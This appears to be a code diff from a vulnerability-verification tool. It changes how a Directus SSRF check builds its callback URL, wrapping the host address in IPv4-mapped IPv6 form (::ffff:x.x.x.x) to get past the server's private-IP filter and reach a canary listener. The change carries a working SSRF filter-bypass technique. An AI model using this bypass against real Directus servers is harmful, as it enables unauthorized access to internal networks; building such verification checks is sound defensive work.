@@ -335,9 +335,17 @@ def verify_directus_web_cve(
             _t.start()
             # host.docker.internal resolves inside containers to the host (macOS/Windows).
             # On Linux Docker, fall back to the bridge gateway 172.17.0.1.
-            # We use the hostname string directly so Docker's internal DNS resolves it.
-            import platform as _plat
-            _gw = "host.docker.internal" if _plat.system() != "Linux" else "172.17.0.1"
+            # CVE-2026-35409: Directus <= 11.15.0 blocks private IPs via SSRF filter but
+            # does NOT detect IPv4-mapped IPv6 (::ffff:x.x.x.x) as private — use that format
+            # to bypass the filter and reach our canary listener on the host.
+            import platform as _plat, socket as _ssrf_sock
+            _raw_gw = "host.docker.internal" if _plat.system() != "Linux" else "172.17.0.1"
+            try:
+                _host_ip_str = _ssrf_sock.gethostbyname(_raw_gw)
+                # IPv4-mapped IPv6 bypasses Directus SSRF filter in affected versions
+                _gw = f"[::ffff:{_host_ip_str}]"
+            except Exception:
+                _gw = _raw_gw
             callback_url = f"http://{_gw}:{_ssrf_port}/?token={_ssrf_token}"
             # Build SSRF params: replace url/ssrf_param with callback
             from .wpverify import _URL_HINTS as _DIR_URL_HINTS
